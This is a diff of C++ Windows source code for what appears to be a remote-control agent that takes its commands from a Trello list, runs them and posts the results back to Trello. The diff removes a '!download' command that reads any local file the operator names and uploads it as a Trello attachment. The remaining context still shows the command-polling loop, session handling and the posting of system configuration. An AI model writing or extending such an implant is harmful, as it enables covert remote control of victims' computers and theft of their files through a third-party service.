@@ -215,105 +215,8 @@ std::string PostSystemConfig(const std::string& sysName,
 }
 
 // ------------------------------------------------------------
-// File download (!download command)
+// File upload (chunked attachments)
 // ------------------------------------------------------------
-static std::string TrimPath(const std::string& path) {
-    size_t start = path.find_first_not_of(" \t");
-    if (start == std::string::npos) return "";
-    size_t end = path.find_last_not_of(" \t");
-    std::string trimmed = path.substr(start, end - start + 1);
-    if (trimmed.size() >= 2 && trimmed.front() == '"' && trimmed.back() == '"')
-        return trimmed.substr(1, trimmed.size() - 2);
-    return trimmed;
-}
-
-static std::string BaseName(const std::string& path) {
-    size_t slash = path.find_last_of("\\/");
-    return (slash != std::string::npos) ? path.substr(slash + 1) : path;
-}
-
-struct FileReadResult {
-    bool ok = false;
-    std::string error;
-    std::vector<uint8_t> data;
-    std::string fileName;
-};
-
-static FileReadResult ReadLocalFile(const std::string& path) {
-    FileReadResult result;
-    std::string filePath = TrimPath(path);
-    if (filePath.empty()) {
-        result.error = "Empty file path.";
-        return result;
-    }
-
-    DWORD attrs = GetFileAttributesA(filePath.c_str());
-    if (attrs == INVALID_FILE_ATTRIBUTES) {
-        result.error = "File not found. Error: " + std::to_string(GetLastError());
-        return result;
-    }
-    if (attrs & FILE_ATTRIBUTE_DIRECTORY) {
-        result.error = "Path is a directory, not a file.";
-        return result;
-    }
-
-    HANDLE hFile = CreateFileA(filePath.c_str(), GENERIC_READ, FILE_SHARE_READ,
-                               NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
-    if (hFile == INVALID_HANDLE_VALUE) {
-        result.error = "Cannot open file. Error: " + std::to_string(GetLastError());
-        return result;
-    }
-
-    LARGE_INTEGER fileSize{};
-    if (!GetFileSizeEx(hFile, &fileSize) || fileSize.QuadPart <= 0) {
-        CloseHandle(hFile);
-        result.error = "File is empty or size query failed.";
-        return result;
-    }
-    if ((uint64_t)fileSize.QuadPart > TRELLO_ATTACHMENT_MAX_BYTES) {
-        CloseHandle(hFile);
-        result.error = "File too large (max 10 MB for Trello attachments).";
-        return result;
-    }
-
-    result.data.resize((size_t)fileSize.QuadPart);
-    DWORD bytesRead = 0;
-    if (!ReadFile(hFile, result.data.data(), (DWORD)result.data.size(), &bytesRead, NULL) ||
-        bytesRead != result.data.size()) {
-        CloseHandle(hFile);
-        result.error = "Failed to read file. Error: " + std::to_string(GetLastError());
-        result.data.clear();
-        return result;
-    }
-    CloseHandle(hFile);
-
-    result.fileName = BaseName(filePath);
-    result.ok = true;
-    return result;
-}
-
-static void HandleDownload(const std::string& filePath, const std::string& resListId) {
-    std::string command = "!download " + filePath;
-    FileReadResult file = ReadLocalFile(filePath);
-    if (!file.ok) {
-        PostResults(command, file.error, resListId);
-        return;
-    }
-
-    std::string cardId = CreateTrelloCard(resListId, command);
-    if (cardId.empty()) {
-        PostResults(command, "Failed to create result card for download.", resListId);
-        return;
-    }
-
-    std::string attachUrl;
-    if (!UploadCardAttachment(cardId, file.fileName, file.data, attachUrl)) {
-        PostResults(command, "Failed to upload attachment to Trello.", resListId);
-        return;
-    }
-    std::cout << "Download attachment uploaded successfully." << std::endl;
-}
-
 static void HandleUpload(const std::string& filePath, const std::string& resListId) {
     std::string command = "upload " + filePath;
     std::string cardId = CreateTrelloCard(resListId, command);
@@ -382,10 +285,6 @@ void CommandPollingLoop(const std::string& cmdListId, const std::string& resList
                 } else {
                     PostResults("!session_stop", "No active session.", resListId);
                 }
-                DeleteCommandCard(cmdId);
-            }
-            else if (command.rfind("!download ", 0) == 0) {
-                HandleDownload(command.substr(10), resListId);
                 DeleteCommandCard(cmdId);
             }
             else if (command.rfind("upload ", 0) == 0) {
